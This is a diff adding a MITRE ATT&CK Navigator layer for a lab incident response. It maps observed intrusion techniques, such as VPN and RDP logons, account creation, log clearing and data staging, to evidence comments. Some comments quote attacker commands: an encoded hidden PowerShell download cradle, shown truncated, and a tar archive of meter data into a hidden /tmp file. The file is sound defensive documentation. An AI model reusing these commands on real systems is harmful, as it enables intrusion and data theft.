@@ -1,0 +1,128 @@
+{
+  "name": "IR-2026-1118-01 ESG SOC incident",
+  "versions": {
+    "attack": "16",
+    "navigator": "5.1.0",
+    "layer": "4.5"
+  },
+  "domain": "enterprise-attack",
+  "description": "Techniques observed in the hidden attack (ESG SOC lab)",
+  "techniques": [
+    {
+      "techniqueID": "T1005",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "observed"
+    },
+    {
+      "techniqueID": "T1021.001",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "RDP logon rahul.mehta on FS-ESG01.sahyadri.local from 10.10.99.23"
+    },
+    {
+      "techniqueID": "T1021.004",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "SSH login meteradmin@meter-gw01 from 10.10.10.21 (password)"
+    },
+    {
+      "techniqueID": "T1027",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "observed"
+    },
+    {
+      "techniqueID": "T1041",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "Staging: 486 MB pulled 10.10.10.21 <- 10.10.30.5 over SSH"
+    },
+    {
+      "techniqueID": "T1059.001",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "PowerShell: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB"
+    },
+    {
+      "techniqueID": "T1070.001",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "Security log cleared by svc_backup2 on FS-ESG01.sahyadri.local"
+    },
+    {
+      "techniqueID": "T1078",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "Successful portal login as rahul.mehta"
+    },
+    {
+      "techniqueID": "T1078.003",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "Admin privileges assigned to svc_backup2 logon"
+    },
+    {
+      "techniqueID": "T1098",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "svc_backup2 added to Administrators by rahul.mehta"
+    },
+    {
+      "techniqueID": "T1105",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "Tool download from 198.51.100.23 (0.0 MB in)"
+    },
+    {
+      "techniqueID": "T1110.001",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "Failed portal login for rahul.mehta"
+    },
+    {
+      "techniqueID": "T1133",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "SSL-VPN login rahul.mehta from 203.0.113.66 (NL) -> 10.10.99.23"
+    },
+    {
+      "techniqueID": "T1136.001",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "Local account svc_backup2 created by rahul.mehta"
+    },
+    {
+      "techniqueID": "T1213",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "ESG document browsing / download / export through the portal as rahul.mehta"
+    },
+    {
+      "techniqueID": "T1548.003",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "sudo as root by meteradmin: /usr/bin/id"
+    },
+    {
+      "techniqueID": "T1560.001",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "Archive via sudo: /bin/tar czf /tmp/.m.tgz /var/lib/meterdata /etc/meter-gw"
+    },
+    {
+      "techniqueID": "T1595.002",
+      "score": 1,
+      "color": "#dc3c3d",
+      "comment": "Vulnerability scan of ESG portal (GET /api/v1/docs -> 200)"
+    }
+  ],
+  "gradient": {
+    "colors": [
+      "#ffffff",
+      "#dc3c3d"
+    ],
+    "minValue": 0,
+    "maxValue": 1
+  }
+}
